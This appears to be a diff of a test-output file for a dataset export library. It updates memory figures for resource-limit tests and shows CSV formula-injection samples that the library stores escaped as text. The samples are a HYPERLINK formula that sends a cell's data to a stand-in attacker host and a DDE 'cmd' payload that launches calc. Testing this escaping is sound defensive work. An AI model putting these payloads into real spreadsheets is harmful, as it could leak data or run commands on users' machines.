@@ -6,7 +6,7 @@ xlsx A6 data_type= s value= 'plain'
 csv lines: ['"\'=HYPERLINK(""http://attacker.invalid/?d=""&B2,""click"")",1', "'+cmd|' /C calc'!A0,2", "'@SUM(1+1),3"]
 ExportResult limitations: ('SEC-010 formula policy: every text cell is written as a string cell, never a formula; 4 text cell(s) (data or header) started with a formula character and are stored verbatim as text.',) ('SEC-010 formula policy: 4 text cell(s) (data or header) starting with = + - @ tab CR LF or a full-width form were prefixed with an apostrophe; numeric cells were not changed.',)
 == multivalue limits ==
-max_values_per_cell=2, cell with 3 values               -> aidatasetkit.core.exceptions.TransformResourceLimitError: Row 0 yields more values than allowed. | 0.00s peakRSS=172MB
-max_total_values=20, 30 values                          -> aidatasetkit.core.exceptions.TransformResourceLimitError: Exploded value count exceeds the configured total. | 0.00s peakRSS=172MB
-max_cell_length=4, 5-char cells                         -> aidatasetkit.core.exceptions.TransformResourceLimitError: Row 0 exceeds the multi-value cell length limit. | 0.00s peakRSS=172MB
-max_rows=5, 10 rows                                     -> aidatasetkit.core.exceptions.TransformResourceLimitError: Frame exceeds the multi-value row limit (10 > 5). | 0.00s peakRSS=172MB
+max_values_per_cell=2, cell with 3 values               -> aidatasetkit.core.exceptions.TransformResourceLimitError: Row 0 yields more values than allowed. | 0.00s peakRSS=173MB
+max_total_values=20, 30 values                          -> aidatasetkit.core.exceptions.TransformResourceLimitError: Exploded value count exceeds the configured total. | 0.00s peakRSS=173MB
+max_cell_length=4, 5-char cells                         -> aidatasetkit.core.exceptions.TransformResourceLimitError: Row 0 exceeds the multi-value cell length limit. | 0.00s peakRSS=173MB
+max_rows=5, 10 rows                                     -> aidatasetkit.core.exceptions.TransformResourceLimitError: Frame exceeds the multi-value row limit (10 > 5). | 0.00s peakRSS=173MB
